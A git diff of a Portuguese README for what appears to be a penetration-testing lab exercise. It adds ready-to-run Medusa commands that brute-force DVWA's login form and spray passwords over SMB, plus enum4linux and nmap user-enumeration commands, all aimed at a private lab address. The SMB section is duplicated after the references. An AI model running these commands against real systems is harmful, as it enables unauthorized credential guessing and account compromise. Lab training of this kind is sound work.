@@ -64,12 +64,16 @@ Para testar formulários de autenticação web na aplicação vulnerável DVWA (
 1. Obtenha o cookie de sessão (`PHPSESSID`) autenticando-se previamente ou capture a requisição.
 2. Utilize o Medusa com o módulo HTTP:
 ```bash
-medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M http -m URL:"/dvwa/vulnerabilities/brute/"
+medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:"dvwa/vulnerabilities/brute/?username=^USER^&password=^PASS^&Login=Login" -m DENY-SIGNAL:"Username and/or password incorrect." -m FORM-METHOD:GET -m COOKIE:"PHPSESSID=<SEU_PHPSESSID>; security=low"
 ```
 *(Nota: Ajustes adicionais nos parâmetros do formulário e cabeçalhos podem ser necessários conforme a versão específica).* 
 
 ### Cenário 3: Password Spraying em SMB
 O protocolo SMB permite testar múltiplos usuários com um conjunto reduzido de senhas para evitar o bloqueio de contas:
+```bash
+enum4linux -U 192.168.56.102
+nmap -p 445 --script smb-enum-users 192.168.56.102
+```
 ```bash
 medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M smbnt -t 4
 ```
@@ -93,3 +97,13 @@ medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M sm
 - [Repositório e Ferramenta Medusa (JoMo-Kun)](https://github.com/jomo-kun/medusa)
 - [Guia Nmap Network Scanning](https://nmap.org/book/man.html)
 - [Plataforma DIO (Digital Innovation One)](https://dio.me/)
+
+### Cenário 3: Password Spraying em SMB
+Antes de executar o Medusa, execute os seguintes comandos para enumeração de usuários:
+```bash
+enum4linux -U 192.168.56.102
+nmap -p 445 --script smb-enum-users 192.168.56.102
+```
+```bash
+medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M smbnt -t 4
+```
